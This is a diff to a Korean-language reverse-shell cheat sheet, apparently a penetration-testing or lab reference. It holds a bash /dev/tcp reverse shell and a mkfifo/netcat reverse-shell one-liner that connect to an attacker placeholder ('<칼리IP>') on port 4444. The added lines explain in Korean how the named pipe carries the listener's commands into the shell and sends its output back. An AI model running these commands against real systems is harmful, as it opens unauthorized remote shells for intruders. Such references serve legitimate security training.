@@ -25,9 +25,12 @@ bash -i >& /dev/tcp/<칼리IP>/4444 0>&1
 ## /dev/tcp 미지원 환경
 
 ```bash
-rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <칼리IP> 4444 > /tmp/f
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <칼리IP> 4444 > /tmp/f
 ```
 
+`/tmp/f`는 명명된 파이프다.  
+리스너에서 보낸 명령은 `nc`의 출력 → `/tmp/f` → `cat` → 셸의 입력으로 전달된다.  
+셸의 표준 출력과 오류는 다시 `nc`를 통해 리스너로 전송된다.  
 ---
 
 ## sh 버전
